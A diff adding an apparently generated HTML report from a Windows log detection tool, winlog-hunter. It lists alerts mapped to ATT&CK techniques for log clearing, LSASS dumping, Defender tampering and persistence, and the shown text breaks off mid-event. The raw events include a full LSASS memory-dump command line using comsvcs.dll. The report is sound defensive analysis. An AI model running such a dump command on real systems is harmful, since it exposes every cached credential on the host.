@@ -1,0 +1,3075 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>winlog-hunter report · 2026-12-21 02:23:20 UTC</title>
+<style>
+:root {
+  --bg: #f6f7f9;
+  --panel: #ffffff;
+  --line: #e4e7ec;
+  --text: #101828;
+  --muted: #667085;
+  --critical: #b42318;
+  --critical-bg: #fee4e2;
+  --high: #c2410c;
+  --high-bg: #ffedd5;
+  --medium: #a16207;
+  --medium-bg: #fef9c3;
+  --low: #1d4ed8;
+  --low-bg: #dbeafe;
+  --info: #475569;
+  --info-bg: #e2e8f0;
+}
+* { box-sizing: border-box; }
+body {
+  margin: 0;
+  background: var(--bg);
+  color: var(--text);
+  font: 15px/1.5 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+  -webkit-font-smoothing: antialiased;
+}
+code, pre, .mono, table.data td { font-family: "SF Mono", ui-monospace, "Cascadia Mono", Menlo, Consolas, monospace; }
+.topbar {
+  background: #0f172a;
+  color: #f8fafc;
+  padding: 26px 40px 22px;
+  border-bottom: 3px solid #334155;
+}
+.topbar .brand { display: flex; align-items: baseline; gap: 14px; }
+.topbar h1 { margin: 0; font-size: 21px; letter-spacing: -0.2px; font-weight: 650; }
+.topbar .tag { font-size: 12px; color: #94a3b8; letter-spacing: 0.06em; text-transform: uppercase; }
+.topbar .meta { margin-top: 10px; font-size: 13px; color: #cbd5e1; }
+.topbar .meta span + span::before { content: "·"; margin: 0 8px; color: #64748b; }
+main { max-width: 1180px; margin: 0 auto; padding: 28px 24px 64px; }
+h2 { font-size: 15px; text-transform: uppercase; letter-spacing: 0.08em; color: var(--muted); margin: 34px 0 12px; font-weight: 600; }
+.tiles { display: grid; grid-template-columns: repeat(4, 1fr); gap: 14px; }
+.tile { background: var(--panel); border: 1px solid var(--line); border-radius: 10px; padding: 16px 18px; }
+.tile .label { font-size: 12px; color: var(--muted); text-transform: uppercase; letter-spacing: 0.06em; }
+.tile .value { font-size: 28px; font-weight: 650; margin-top: 6px; letter-spacing: -0.5px; }
+.tile .note { font-size: 12px; color: var(--muted); margin-top: 2px; }
+.panel { background: var(--panel); border: 1px solid var(--line); border-radius: 10px; overflow: hidden; }
+.bar { display: flex; height: 12px; background: #eef0f3; }
+.bar div { height: 100%; }
+.legend { display: flex; flex-wrap: wrap; gap: 16px; padding: 12px 16px; font-size: 13px; color: var(--muted); }
+.legend .dot { display: inline-block; width: 9px; height: 9px; border-radius: 2px; margin-right: 6px; }
+table { width: 100%; border-collapse: collapse; }
+table.data th {
+  text-align: left; font-size: 12px; text-transform: uppercase; letter-spacing: 0.05em;
+  color: var(--muted); font-weight: 600; padding: 10px 14px; border-bottom: 1px solid var(--line);
+  background: #fbfcfd; white-space: nowrap;
+}
+table.data td { padding: 11px 14px; border-bottom: 1px solid #f0f2f5; font-size: 13px; vertical-align: top; }
+table.data tr:last-child td { border-bottom: 0; }
+table.data tbody tr:hover { background: #fafbfc; }
+.nowrap { white-space: nowrap; }
+.chip { display: inline-block; padding: 2px 9px; border-radius: 999px; font-size: 11px; font-weight: 700;
+        letter-spacing: 0.04em; text-transform: uppercase; white-space: nowrap; }
+.chip.critical { color: var(--critical); background: var(--critical-bg); }
+.chip.high { color: var(--high); background: var(--high-bg); }
+.chip.medium { color: var(--medium); background: var(--medium-bg); }
+.chip.low { color: var(--low); background: var(--low-bg); }
+.chip.info { color: var(--info); background: var(--info-bg); }
+a { color: #1d4ed8; text-decoration: none; }
+a:hover { text-decoration: underline; }
+.muted { color: var(--muted); }
+.alert { background: var(--panel); border: 1px solid var(--line); border-left: 4px solid var(--line);
+         border-radius: 10px; padding: 18px 20px; margin-bottom: 14px; }
+.alert.critical { border-left-color: var(--critical); }
+.alert.high { border-left-color: var(--high); }
+.alert.medium { border-left-color: var(--medium); }
+.alert.low { border-left-color: var(--low); }
+.alert.info { border-left-color: var(--info); }
+.alert .head { display: flex; align-items: center; gap: 10px; flex-wrap: wrap; }
+.alert .head .rule-id { font-family: "SF Mono", ui-monospace, Menlo, monospace; font-size: 12px; color: var(--muted); }
+.alert .head h3 { margin: 0; font-size: 16px; font-weight: 640; }
+.alert .grid { display: grid; grid-template-columns: repeat(4, minmax(0, 1fr)); gap: 10px 18px; margin: 14px 0 4px; }
+.alert .grid .k { font-size: 11px; text-transform: uppercase; letter-spacing: 0.05em; color: var(--muted); }
+.alert .grid .v { font-size: 13px; word-break: break-word; }
+.alert p.desc { margin: 12px 0 0; font-size: 14px; color: #344054; }
+.alert .refs { margin: 10px 0 0; padding-left: 18px; font-size: 13px; }
+details { margin-top: 12px; }
+details summary { cursor: pointer; font-size: 13px; color: #1d4ed8; }
+details pre { background: #0f172a; color: #e2e8f0; padding: 14px 16px; border-radius: 8px;
+              overflow-x: auto; font-size: 12px; line-height: 1.45; margin: 10px 0 0; }
+.event-table { margin-top: 14px; border: 1px solid var(--line); border-radius: 8px; overflow: hidden; }
+.event-table th { font-size: 11px; }
+.event-table td { font-size: 12px; }
+.empty { padding: 26px; text-align: center; color: var(--muted); }
+footer { max-width: 1180px; margin: 0 auto; padding: 0 24px 40px; font-size: 12px; color: var(--muted); }
+@media print { body { background: #fff; } .topbar { background: #0f172a !important; -webkit-print-color-adjust: exact; } }
+</style>
+</head>
+<body>
+<header class="topbar">
+  <div class="brand"><h1>winlog-hunter</h1><span class="tag">detection report</span></div>
+  <div class="meta">
+    <span>Scan 2026-12-21 02:23:20 UTC</span>
+    <span>38 events from defense_evasion.json, security_persistence.json, sysmon_credential_access.json, sysmon_execution.json</span>
+    <span>15 rules</span>
+    <span>23 ms</span>
+  </div>
+</header>
+<main>
+  <div class="tiles"><div class="tile"><div class="label">Alerts</div><div class="value">23</div><div class="note">15 rules fired</div></div><div class="tile"><div class="label">Critical + high</div><div class="value">20</div><div class="note">triage these first</div></div><div class="tile"><div class="label">Events scanned</div><div class="value">38</div><div class="note">4 log file(s)</div></div><div class="tile"><div class="label">ATT&amp;CK techniques</div><div class="value">14</div><div class="note">15 rules evaluated</div></div></div>
+
+  <h2>Severity breakdown</h2>
+  <div class="panel"><div class="bar"><div class="critical" style="width:17.39%;background:var(--critical)"></div><div class="high" style="width:69.57%;background:var(--high)"></div><div class="medium" style="width:13.04%;background:var(--medium)"></div></div><div class="legend"><span><span class="dot" style="background:var(--critical)"></span>Critical 4</span><span><span class="dot" style="background:var(--high)"></span>High 16</span><span><span class="dot" style="background:var(--medium)"></span>Medium 3</span><span><span class="dot" style="background:var(--low)"></span>Low 0</span><span><span class="dot" style="background:var(--info)"></span>Info 0</span></div></div>
+
+  <h2 id="alerts">Alerts</h2>
+  <div class="panel">
+    <table class="data">
+      <thead><tr>
+        <th>ID</th><th>Severity</th><th>Time (UTC)</th><th>Rule</th>
+        <th>ATT&amp;CK technique</th><th>Host</th><th>User</th><th>Events</th>
+      </tr></thead>
+      <tbody><tr><td class="mono muted nowrap">ALT-0001</td><td><span class="chip critical">Critical</span></td><td class="mono nowrap">2026-12-19 09:58:44 UTC</td><td>Event log cleared<div class="muted mono" style="font-size:11px">WH-012</div></td><td><a href="https://attack.mitre.org/techniques/T1070/001/">T1070.001 Indicator Removal: Clear Windows Event Logs</a></td><td class="mono nowrap">DC-01</td><td class="mono nowrap">administrator</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0002</td><td><span class="chip critical">Critical</span></td><td class="mono nowrap">2026-12-19 09:32:15 UTC</td><td>Known credential dumping tool<div class="muted mono" style="font-size:11px">WH-005</div></td><td><a href="https://attack.mitre.org/techniques/T1003/001/">T1003.001 OS Credential Dumping: LSASS Memory</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0003</td><td><span class="chip critical">Critical</span></td><td class="mono nowrap">2026-12-19 09:31:07 UTC</td><td>LSASS memory access from a non-system process<div class="muted mono" style="font-size:11px">WH-004</div></td><td><a href="https://attack.mitre.org/techniques/T1003/001/">T1003.001 OS Credential Dumping: LSASS Memory</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">-</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0004</td><td><span class="chip critical">Critical</span></td><td class="mono nowrap">2026-12-19 09:31:06 UTC</td><td>Known credential dumping tool<div class="muted mono" style="font-size:11px">WH-005</div></td><td><a href="https://attack.mitre.org/techniques/T1003/001/">T1003.001 OS Credential Dumping: LSASS Memory</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0005</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:55:02 UTC</td><td>WMI event subscription created<div class="muted mono" style="font-size:11px">WH-009</div></td><td><a href="https://attack.mitre.org/techniques/T1546/003/">T1546.003 Event Triggered Execution: WMI Event Subscription</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0006</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:55:01 UTC</td><td>WMI event subscription created<div class="muted mono" style="font-size:11px">WH-009</div></td><td><a href="https://attack.mitre.org/techniques/T1546/003/">T1546.003 Event Triggered Execution: WMI Event Subscription</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0007</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:55:00 UTC</td><td>WMI event subscription created<div class="muted mono" style="font-size:11px">WH-009</div></td><td><a href="https://attack.mitre.org/techniques/T1546/003/">T1546.003 Event Triggered Execution: WMI Event Subscription</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0008</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:53:40 UTC</td><td>Windows Defender protection disabled<div class="muted mono" style="font-size:11px">WH-011</div></td><td><a href="https://attack.mitre.org/techniques/T1562/001/">T1562.001 Impair Defenses: Disable or Modify Tools</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0009</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:53:02 UTC</td><td>Windows Defender protection disabled<div class="muted mono" style="font-size:11px">WH-011</div></td><td><a href="https://attack.mitre.org/techniques/T1562/001/">T1562.001 Impair Defenses: Disable or Modify Tools</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0010</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:52:11 UTC</td><td>Windows Defender protection disabled<div class="muted mono" style="font-size:11px">WH-011</div></td><td><a href="https://attack.mitre.org/techniques/T1562/001/">T1562.001 Impair Defenses: Disable or Modify Tools</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">-</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0011</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:45:10 UTC</td><td>Account added to a privileged group<div class="muted mono" style="font-size:11px">WH-014</div></td><td><a href="https://attack.mitre.org/techniques/T1098/">T1098 Account Manipulation</a></td><td class="mono nowrap">DC-01</td><td class="mono nowrap">a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0012</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:44:03 UTC</td><td>Local user account created<div class="muted mono" style="font-size:11px">WH-013</div></td><td><a href="https://attack.mitre.org/techniques/T1136/001/">T1136.001 Create Account: Local Account</a></td><td class="mono nowrap">DC-01</td><td class="mono nowrap">a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0013</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:41:20 UTC</td><td>New service installed outside the system directories<div class="muted mono" style="font-size:11px">WH-008</div></td><td><a href="https://attack.mitre.org/techniques/T1543/003/">T1543.003 Create or Modify System Process: Windows Service</a></td><td class="mono nowrap">SRV-APP-02</td><td class="mono nowrap">-</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0014</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:34:02 UTC</td><td>Local credential hive or NTDS copy<div class="muted mono" style="font-size:11px">WH-006</div></td><td><a href="https://attack.mitre.org/techniques/T1003/002/">T1003.002 OS Credential Dumping: Security Account Manager</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0015</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:33:40 UTC</td><td>Local credential hive or NTDS copy<div class="muted mono" style="font-size:11px">WH-006</div></td><td><a href="https://attack.mitre.org/techniques/T1003/002/">T1003.002 OS Credential Dumping: Security Account Manager</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0016</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:32:15 UTC</td><td>Signed binary proxy execution (mshta, regsvr32, rundll32, certutil)<div class="muted mono" style="font-size:11px">WH-003</div></td><td><a href="https://attack.mitre.org/techniques/T1218/">T1218 System Binary Proxy Execution</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0017</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:16:02 UTC</td><td>Signed binary proxy execution (mshta, regsvr32, rundll32, certutil)<div class="muted mono" style="font-size:11px">WH-003</div></td><td><a href="https://attack.mitre.org/techniques/T1218/">T1218 System Binary Proxy Execution</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0018</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:15:41 UTC</td><td>Signed binary proxy execution (mshta, regsvr32, rundll32, certutil)<div class="muted mono" style="font-size:11px">WH-003</div></td><td><a href="https://attack.mitre.org/techniques/T1218/">T1218 System Binary Proxy Execution</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0019</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:14:25 UTC</td><td>PowerShell download cradle<div class="muted mono" style="font-size:11px">WH-002</div></td><td><a href="https://attack.mitre.org/techniques/T1105/">T1105 Ingress Tool Transfer</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0020</td><td><span class="chip high">High</span></td><td class="mono nowrap">2026-12-19 09:14:22 UTC</td><td>Encoded PowerShell command line<div class="muted mono" style="font-size:11px">WH-001</div></td><td><a href="https://attack.mitre.org/techniques/T1059/001/">T1059.001 Command and Scripting Interpreter: PowerShell</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0021</td><td><span class="chip medium">Medium</span></td><td class="mono nowrap">2026-12-19 09:54:15 UTC</td><td>Run key modified<div class="muted mono" style="font-size:11px">WH-010</div></td><td><a href="https://attack.mitre.org/techniques/T1547/001/">T1547.001 Boot or Logon Autostart Execution: Registry Run Keys</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">CORP\a.hassan</td><td class="mono">1</td></tr><tr><td class="mono muted nowrap">ALT-0022</td><td><span class="chip medium">Medium</span></td><td class="mono nowrap">2026-12-19 09:47:04 UTC</td><td>Repeated failed logons against one account<div class="muted mono" style="font-size:11px">WH-015</div></td><td><a href="https://attack.mitre.org/techniques/T1110/">T1110 Brute Force</a></td><td class="mono nowrap">DC-01</td><td class="mono nowrap">administrator</td><td class="mono">6</td></tr><tr><td class="mono muted nowrap">ALT-0023</td><td><span class="chip medium">Medium</span></td><td class="mono nowrap">2026-12-19 09:40:12 UTC</td><td>Scheduled task created outside the Windows task tree<div class="muted mono" style="font-size:11px">WH-007</div></td><td><a href="https://attack.mitre.org/techniques/T1053/005/">T1053.005 Scheduled Task/Job: Scheduled Task</a></td><td class="mono nowrap">WS-FIN-07</td><td class="mono nowrap">a.hassan</td><td class="mono">1</td></tr></tbody>
+    </table>
+  </div>
+
+  <h2 id="detail">Alert detail</h2>
+  
+<article class="alert critical">
+  <div class="head">
+    <span class="chip critical">Critical</span>
+    <span class="rule-id">ALT-0001 · WH-012</span>
+    <h3>Event log cleared</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:58:44 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">DC-01</div></div>
+    <div><div class="k">User</div><div class="v mono">administrator</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1070/001/">T1070.001 Indicator Removal: Clear Windows Event Logs</a></div></div>
+  </div>
+  <p class="desc">The security log or the Sysmon log was cleared. There is almost no legitimate reason to clear these on a production host, and it removes the evidence of everything the attacker did before it.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1070/001/">https://attack.mitre.org/techniques/T1070/001/</a></li><li><a href="https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-1102">https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-1102</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:58:44 UTC</td><td>1102</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 1102,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 104,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:58:44.332Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4137,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-5-21-8842-1104-1104&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;administrator&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x8c31f2&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert critical">
+  <div class="head">
+    <span class="chip critical">Critical</span>
+    <span class="rule-id">ALT-0002 · WH-005</span>
+    <h3>Known credential dumping tool</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:32:15 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1003/001/">T1003.001 OS Credential Dumping: LSASS Memory</a></div></div>
+  </div>
+  <p class="desc">The command line names a credential dumping tool or the built-in dump trick that copies LSASS through comsvcs.dll. Assume every credential that was cached on the host is compromised.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1003/001/">https://attack.mitre.org/techniques/T1003/001/</a></li><li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/procdump">https://learn.microsoft.com/en-us/sysinternals/downloads/procdump</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:32:15 UTC</td><td>1</td><td>rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 636 C:\Windows\Temp\lsass.dmp full</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:32:15.330Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4111,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:32:15.330&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6118-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6118&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\rundll32.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\rundll32.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\rundll32.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 636 C:\\Windows\\Temp\\lsass.dmp full&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6119-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6119&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;cmd.exe\&quot; /c rundll32 comsvcs.dll, MiniDump 636 C:\\Windows\\Temp\\lsass.dmp full&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert critical">
+  <div class="head">
+    <span class="chip critical">Critical</span>
+    <span class="rule-id">ALT-0003 · WH-004</span>
+    <h3>LSASS memory access from a non-system process</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:31:07 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">-</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1003/001/">T1003.001 OS Credential Dumping: LSASS Memory</a></div></div>
+  </div>
+  <p class="desc">A process opened a handle to lsass.exe with the access rights credential dumpers ask for. Windows components and some security products touch LSASS too, so confirm the source image before escalating.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1003/001/">https://attack.mitre.org/techniques/T1003/001/</a></li><li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon">https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetImage</th><th>GrantedAccess</th><th>SourceImage</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:31:07 UTC</td><td>10</td><td>C:\Windows\System32\lsass.exe</td><td>0x1fffff</td><td>C:\Users\a.hassan\AppData\Local\Temp\procdump64.exe</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 10,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:31:07.774Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4109,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:31:07.774&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SourceProcessGUID&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-7784-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SourceProcessId&quot;,
+            &quot;#text&quot;: &quot;7784&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SourceThreadId&quot;,
+            &quot;#text&quot;: &quot;812&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SourceImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Users\\a.hassan\\AppData\\Local\\Temp\\procdump64.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetProcessGUID&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-720-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetProcessId&quot;,
+            &quot;#text&quot;: &quot;720&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\lsass.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;GrantedAccess&quot;,
